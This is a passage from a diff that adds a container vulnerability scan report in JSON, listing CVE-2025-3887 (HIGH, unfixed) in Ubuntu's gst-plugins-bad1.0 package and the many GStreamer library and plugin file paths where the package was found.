+            "text": "Vulnerability    :CVE-2025-3887                                                                                      \nSeverity         :HIGH                                                                                               \nPackage          :pkg:deb/ubuntu/gst-plugins-bad1.0@1.24.2-1ubuntu4?os_distro=noble&os_name=ubuntu&os_version=24.04  \nAffected range   :>=0                                                                                                \nFixed version    :not fixed                                                                                          \nEPSS Score       :0.009290                                                                                           \nEPSS Percentile  :0.622030                                                                                           \n"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/doc/gstreamer1.0-plugins-bad/copyright"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/doc/libgstreamer-plugins-bad1.0-0/copyright"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/var/lib/dpkg/info/gstreamer1.0-plugins-bad:arm64.md5sums"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/var/lib/dpkg/info/libgstreamer-plugins-bad1.0-0:arm64.md5sums"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/var/lib/dpkg/status"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaccurip.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstadpcmdec.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstadpcmenc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaes.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaiff.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstanalyticsoverlay.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaom.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstasfmux.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstassrender.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaudiobuffersplit.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaudiofxbad.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaudiolatency.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaudiomixmatrix.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstaudiovisualizers.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstautoconvert.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstavtp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstbayer.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstbluez.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstbs2b.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstbz2.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstchromaprint.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstclosedcaption.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstcodec2json.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstcodecalpha.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstcodectimestamper.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstcoloreffects.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstcolormanagement.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstcurl.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdash.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdc1394.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstde265.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdebugutilsbad.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdecklink.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdirectfb.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdtls.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdtsdec.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdvb.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdvbsubenc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdvbsuboverlay.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstdvdspu.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfaad.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfaceoverlay.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfbdevsink.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfestival.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfieldanalysis.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstflite.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfluidsynthmidi.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfreeverb.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstfrei0r.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstgaudieffects.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstgdp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstgeometrictransform.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstgme.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstgsm.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstgtkwayland.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgsthls.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstid3tag.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstinsertbin.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstinter.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstinterlace.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstipcpipeline.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstivfparse.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstivtc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstjp2kdecimator.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstkms.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstladspa.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstlc3.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstldac.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstlegacyrawparse.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstlv2.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmidi.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmodplug.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmpeg2enc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmpegpsdemux.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmpegpsmux.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmpegtsdemux.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmpegtsmux.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmplex.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmse.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmusepack.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstmxf.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstneonhttpsrc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstnetsim.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstnvcodec.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenal.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenaptx.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenexr.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenh264.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenjpeg.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenmpt.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopenni2.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstopusparse.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstpcapparse.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstpnm.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstproxy.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstqroverlay.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstremovesilence.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstresindvd.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrfbsrc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrist.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrsvg.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrtmp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrtmp2.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrtpmanagerbad.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstrtponvif.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsbc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsctp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsdpelem.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsegmentclip.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstshm.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsiren.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsmooth.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsmoothstreaming.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsndfile.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsoundtouch.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstspandsp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstspeed.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsrt.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsrtp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsubenc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstsvtav1.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstswitchbin.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstteletext.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgsttimecode.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgsttranscode.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstttmlsubs.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstunixfd.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstuvcgadget.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstuvch264.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstv4l2codecs.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstva.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvideofiltersbad.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvideoframe_audiolevel.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvideoparsersbad.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvideosignal.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvmnc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvoaacenc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvoamrwbenc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstvulkan.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstwaylandsink.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstwebp.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstwebrtc.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstwildmidi.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstx265.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgsty4mdec.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstzbar.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/gstreamer-1.0/libgstzxing.so"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstadaptivedemux-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstanalytics-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstbadaudio-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstcodecparsers-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstcodecs-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstcuda-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstdxva-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstinsertbin-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstisoff-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstmpegts-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstmse-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstplay-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstplayer-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstsctp-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgsttranscoder-1.0.so.0"
+                }
+              }
+            },
+            {
